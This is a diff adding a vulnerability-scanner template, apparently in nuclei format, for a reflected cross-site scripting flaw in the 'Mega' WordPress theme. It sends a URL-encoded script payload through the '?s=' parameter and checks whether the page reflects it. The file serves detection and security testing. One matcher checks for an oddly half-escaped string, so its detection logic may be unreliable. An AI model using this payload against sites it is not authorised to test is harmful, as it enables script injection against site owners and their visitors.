@@ -1,0 +1,31 @@
+id: wp-mega-theme
+name: Mega Wordpress Theme - Cross site scripting
+author: r3Y3r53
+severity: medium
+description: WordPress theme with a 'Mega-Theme' design is vulnerable to a reflected XSS attack through the '?s=' parameter.
+tags:
+- wp
+- wp-theme
+- wordpress
+- xss
+- mega
+- vuln
+- nuclei
+references:
+- https://cxsecurity.com/issue/WLB-2021120027
+- https://www.zhaket.com/web/megawp-wordpress-theme
+info:
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /?s=%22%3E%3Cscript%3Ealert(`document.domain`)%3C/script%3E
+  redirects: false
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    condition: and
+    dsl:
+    - status_code == 200
+    - contains(content_type, "text/html")
+    - contains(body, "script&gt;alert(`document.domain`)&lt;/script") && contains(body, "mega-theme")
